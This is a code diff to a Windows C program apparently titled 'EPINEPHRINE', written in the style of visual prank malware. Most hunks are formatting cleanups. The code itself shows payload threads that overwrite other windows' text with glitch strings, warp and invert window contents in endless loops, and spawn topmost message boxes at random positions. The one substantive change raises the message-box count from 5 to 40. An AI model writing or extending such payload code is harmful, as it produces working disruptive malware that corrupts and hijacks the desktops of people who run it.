@@ -4,7 +4,7 @@ static LRESULT CALLBACK CbtRandomPosHook( int code, WPARAM wparam, LPARAM lparam
 {
 	if( code == HCBT_ACTIVATE )
 	{
-		HWND hwnd = ( HWND ) wparam;
+		HWND hwnd = ( HWND )wparam;
 		RECT rect;
 
 		if( GetWindowRect( hwnd, &rect ) )
@@ -14,8 +14,8 @@ static LRESULT CALLBACK CbtRandomPosHook( int code, WPARAM wparam, LPARAM lparam
 			int max_x = ( Width > box_w ) ? ( Width - box_w ) : 1;
 			int max_y = ( Height > box_h ) ? ( Height - box_h ) : 1;
 
-			int pos_x = X + ( int ) ( Xorshift32( ) % ( uint32_t ) max_x );
-			int pos_y = Y + ( int ) ( Xorshift32( ) % ( uint32_t ) max_y );
+			int pos_x = X + ( int )( Xorshift32( ) % ( uint32_t )max_x );
+			int pos_y = Y + ( int )( Xorshift32( ) % ( uint32_t )max_y );
 
 			SetWindowPos( hwnd, HWND_TOPMOST, pos_x, pos_y, 0, 0, SWP_NOSIZE | SWP_NOACTIVATE );
 		}
@@ -40,7 +40,7 @@ static DWORD WINAPI SingleMsgBoxProc( LPVOID param )
 		MB_ICONSTOP
 	};
 
-	uint32_t idx = ( uint32_t ) ( uintptr_t ) param;
+	uint32_t idx = ( uint32_t )( uintptr_t )param;
 	HHOOK    hook = SetWindowsHookExW( WH_CBT, CbtRandomPosHook, NULL, GetCurrentThreadId( ) );
 
 	MessageBoxW( NULL, MESSAGES[ idx & 3 ], L"EPINEPHRINE", MB_OK | ICON_TYPES[ idx & 3 ] );
@@ -68,20 +68,12 @@ static void CorruptWindowText( HWND hwnd )
 	LPCWSTR   text = GLITCH_STRINGS[ Xorshift32( ) % 6 ];
 	DWORD_PTR result = 0;
 
-	SendMessageTimeoutW(
-		hwnd,
-		WM_SETTEXT,
-		0,
-		( LPARAM ) text,
-		SMTO_ABORTIFHUNG | SMTO_NOTIMEOUTIFNOTHUNG,
-		TIMEOUT_MS,
-		&result
-	);
+	SendMessageTimeoutW( hwnd, WM_SETTEXT, 0, ( LPARAM )text, SMTO_ABORTIFHUNG | SMTO_NOTIMEOUTIFNOTHUNG, TIMEOUT_MS, &result );
 }
 
 static BOOL CALLBACK CorruptChildTextProc( HWND hwnd, LPARAM lparam )
 {
-	( void ) lparam;
+	( void )lparam;
 
 	if( IsWindowVisible( hwnd ) && ( GetWindowTextLengthW( hwnd ) > 0 ) )
 	{
@@ -93,6 +85,8 @@ static BOOL CALLBACK CorruptChildTextProc( HWND hwnd, LPARAM lparam )
 
 static BOOL CALLBACK CorruptTopWindowProc( HWND hwnd, LPARAM lparam )
 {
+	( void )lparam;
+
 	typedef HRESULT( WINAPI *DWM_GET_WINDOW_ATTR_FN )( HWND, DWORD, PVOID, DWORD );
 
 	const DWORD DWMWA_CLOAKED_ATTR = 14;
@@ -103,8 +97,6 @@ static BOOL CALLBACK CorruptTopWindowProc( HWND hwnd, LPARAM lparam )
 	LONG  style;
 	LONG  ex_style;
 	DWORD cloaked = 0;
-
-	( void ) lparam;
 
 	if( !IsWindowVisible( hwnd ) || IsIconic( hwnd ) )
 	{
@@ -129,7 +121,7 @@ static BOOL CALLBACK CorruptTopWindowProc( HWND hwnd, LPARAM lparam )
 		HMODULE dwmapi = LoadLibraryW( L"dwmapi.dll" );
 		if( dwmapi != NULL )
 		{
-			s_dwm_get_attr = ( DWM_GET_WINDOW_ATTR_FN ) GetProcAddress( dwmapi, "DwmGetWindowAttribute" );
+			s_dwm_get_attr = ( DWM_GET_WINDOW_ATTR_FN )GetProcAddress( dwmapi, "DwmGetWindowAttribute" );
 		}
 		s_dwm_checked = TRUE;
 	}
@@ -154,6 +146,8 @@ static BOOL CALLBACK CorruptTopWindowProc( HWND hwnd, LPARAM lparam )
 
 static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 {
+	( void )lparam;
+
 	typedef HRESULT( WINAPI *DWM_GET_WINDOW_ATTR_FN )( HWND, DWORD, PVOID, DWORD );
 
 	const DWORD DWMWA_CLOAKED_ATTR = 14;
@@ -177,8 +171,6 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 	HDC   win_dc;
 	int   cw;
 	int   ch;
-
-	( void ) lparam;
 
 	if( !IsWindowVisible( hwnd ) || IsIconic( hwnd ) )
 	{
@@ -208,7 +200,7 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 		HMODULE dwmapi = LoadLibraryW( L"dwmapi.dll" );
 		if( dwmapi != NULL )
 		{
-			s_dwm_get_attr = ( DWM_GET_WINDOW_ATTR_FN ) GetProcAddress( dwmapi, "DwmGetWindowAttribute" );
+			s_dwm_get_attr = ( DWM_GET_WINDOW_ATTR_FN )GetProcAddress( dwmapi, "DwmGetWindowAttribute" );
 		}
 		s_dwm_checked = TRUE;
 	}
@@ -243,23 +235,11 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 	{
 		case 0:
 		{
-			int   inset_x = 10 + ( int ) ( Xorshift32( ) & 15 );
+			int   inset_x = 10 + ( int )( Xorshift32( ) & 15 );
 			int   inset_y = ( inset_x * ch ) / cw;
 			DWORD rop = ( Xorshift32( ) & 1 ) ? SRCINVERT : SRCCOPY;
 
-			StretchBlt(
-				win_dc,
-				inset_x,
-				inset_y,
-				cw - ( inset_x * 2 ),
-				ch - ( inset_y * 2 ),
-				win_dc,
-				0,
-				0,
-				cw,
-				ch,
-				rop
-			);
+			StretchBlt( win_dc, inset_x, inset_y, cw - ( inset_x * 2 ), ch - ( inset_y * 2 ), win_dc, 0, 0, cw, ch, rop );
 			break;
 		}
 
@@ -267,7 +247,7 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 		{
 			POINT pts[ 3 ];
 			int   dir = ( Xorshift32( ) & 1 ) ? 1 : -1;
-			int   twist = dir * ( 12 + ( int ) ( Xorshift32( ) & 15 ) );
+			int   twist = dir * ( 12 + ( int )( Xorshift32( ) & 15 ) );
 
 			pts[ 0 ].x = twist;
 			pts[ 0 ].y = 0;
@@ -285,23 +265,13 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 			int iter;
 			for( iter = 0; iter < 6; iter++ )
 			{
-				int slice_w = ( int ) ( Xorshift32( ) % 24 ) + 6;
-				int src_x = ( cw > slice_w ) ? ( int ) ( Xorshift32( ) % ( uint32_t ) ( cw - slice_w ) ) : 0;
-				int drop_y = ( int ) ( Xorshift32( ) % 16 ) + 4;
+				int slice_w = ( int )( Xorshift32( ) % 24 ) + 6;
+				int src_x = ( cw > slice_w ) ? ( int )( Xorshift32( ) % ( uint32_t )( cw - slice_w ) ) : 0;
+				int drop_y = ( int )( Xorshift32( ) % 16 ) + 4;
 
 				if( ch > drop_y )
 				{
-					BitBlt(
-						win_dc,
-						src_x,
-						drop_y,
-						slice_w,
-						ch - drop_y,
-						win_dc,
-						src_x,
-						0,
-						SRCCOPY
-					);
+					BitBlt( win_dc, src_x, drop_y, slice_w, ch - drop_y, win_dc, src_x, 0, SRCCOPY );
 				}
 			}
 			break;
@@ -311,10 +281,10 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 		{
 			int   bw = ( cw / 3 ) + 16;
 			int   bh = ( ch / 3 ) + 16;
-			int   sx = ( cw > bw ) ? ( int ) ( Xorshift32( ) % ( uint32_t ) ( cw - bw ) ) : 0;
-			int   sy = ( ch > bh ) ? ( int ) ( Xorshift32( ) % ( uint32_t ) ( ch - bh ) ) : 0;
-			int   dx = ( cw > bw ) ? ( int ) ( Xorshift32( ) % ( uint32_t ) ( cw - bw ) ) : 0;
-			int   dy = ( ch > bh ) ? ( int ) ( Xorshift32( ) % ( uint32_t ) ( ch - bh ) ) : 0;
+			int   sx = ( cw > bw ) ? ( int )( Xorshift32( ) % ( uint32_t )( cw - bw ) ) : 0;
+			int   sy = ( ch > bh ) ? ( int )( Xorshift32( ) % ( uint32_t )( ch - bh ) ) : 0;
+			int   dx = ( cw > bw ) ? ( int )( Xorshift32( ) % ( uint32_t )( cw - bw ) ) : 0;
+			int   dy = ( ch > bh ) ? ( int )( Xorshift32( ) % ( uint32_t )( ch - bh ) ) : 0;
 			DWORD rop = ( Xorshift32( ) & 1 ) ? DSTINVERT : SRCINVERT;
 
 			BitBlt( win_dc, dx, dy, bw, bh, win_dc, sx, sy, rop );
@@ -349,9 +319,9 @@ static BOOL CALLBACK WarpWindowClientProc( HWND hwnd, LPARAM lparam )
 
 static DWORD WINAPI TextSubPayloadThread( LPVOID param )
 {
-	const DWORD CORRUPT_INTERVAL_MS = 120;
+	( void )param;
 
-	( void ) param;
+	const DWORD CORRUPT_INTERVAL_MS = 120;
 
 	while( TRUE )
 	{
@@ -364,9 +334,9 @@ static DWORD WINAPI TextSubPayloadThread( LPVOID param )
 
 static DWORD WINAPI ClientWarpSubPayloadThread( LPVOID param )
 {
-	const DWORD WARP_INTERVAL_MS = 45;
+	( void )param;
 
-	( void ) param;
+	const DWORD WARP_INTERVAL_MS = 45;
 
 	while( TRUE )
 	{
@@ -379,16 +349,16 @@ static DWORD WINAPI ClientWarpSubPayloadThread( LPVOID param )
 
 static DWORD WINAPI MsgBoxSubPayloadThread( LPVOID param )
 {
+	( void )param;
+
 	const DWORD SPAWN_INTERVAL_MS = 150;
-	const int   MAX_BOX_COUNT = 5;
+	const int   MAX_BOX_COUNT = 40;
 
 	int count;
 
-	( void ) param;
-
 	for( count = 0; count < MAX_BOX_COUNT; count++ )
 	{
-		HANDLE th = CreateThread( NULL, 0, SingleMsgBoxProc, ( LPVOID ) ( uintptr_t ) count, 0, NULL );
+		HANDLE th = CreateThread( NULL, 0, SingleMsgBoxProc, ( LPVOID )( uintptr_t )count, 0, NULL );
 		if( th != NULL )
 		{
 			CloseHandle( th );
